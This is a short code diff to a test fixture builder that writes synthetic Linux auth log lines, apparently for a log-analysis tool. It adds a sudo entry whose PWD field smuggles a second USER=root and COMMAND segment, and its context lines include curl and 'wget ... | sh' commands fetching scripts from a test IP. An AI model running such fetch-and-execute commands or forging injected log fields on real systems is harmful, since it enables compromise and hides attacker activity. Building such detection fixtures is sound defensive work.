@@ -383,6 +383,7 @@ def build_linux_fixture(root: Path) -> None:
                 "Apr 27 12:00:00 host sshd[100]: Accepted publickey for alice from 203.0.113.55 port 54422 ssh2",
                 "Apr 27 12:01:00 host sshd[101]: Failed password for invalid user admin from 198.51.100.44 port 3333 ssh2",
                 "Apr 27 12:02:00 host sudo: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/curl http://203.0.113.99/payload.sh",
+                "Apr 27 12:02:30 host sudo: alice : TTY=pts/0 ; PWD=/tmp/a ; USER=nobody ; COMMAND=/bin/true ; b ; USER=root ; COMMAND=/usr/bin/id",
                 "Apr 27 12:03:00 host CRON[205]: (root) CMD (/usr/bin/wget http://203.0.113.99/job.sh -O- | sh)",
             ]
         )
